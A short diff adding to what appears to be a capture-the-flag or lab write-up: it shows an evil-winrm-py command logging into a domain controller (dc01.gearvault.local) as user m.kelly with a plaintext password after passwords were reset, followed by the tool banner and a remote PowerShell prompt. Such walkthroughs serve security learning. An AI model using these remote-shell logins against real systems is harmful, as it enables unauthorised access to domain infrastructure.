@@ -718,6 +718,17 @@ Ill change both of their passwords
 # Access over WINRM as `m.kelly` 
 
 ```python
+evil-winrm-py -i dc01.gearvault.local -u m.kelly -p 'Password123!'
+          _ _            _                             
+  _____ _(_| |_____ __ _(_)_ _  _ _ _ __ ___ _ __ _  _ 
+ / -_\ V | | |___\ V  V | | ' \| '_| '  |___| '_ | || |
+ \___|\_/|_|_|    \_/\_/|_|_||_|_| |_|_|_|  | .__/\_, |
+                                            |_|   |__/  v1.7.0
+
+[*] Connecting to 'dc01.gearvault.local:5985' as 'm.kelly'
+evil-winrm-py PS C:\Users\m.kelly\Documents>
+
+...[SNIP]...
 
 evil-winrm-py PS C:\> dir
 
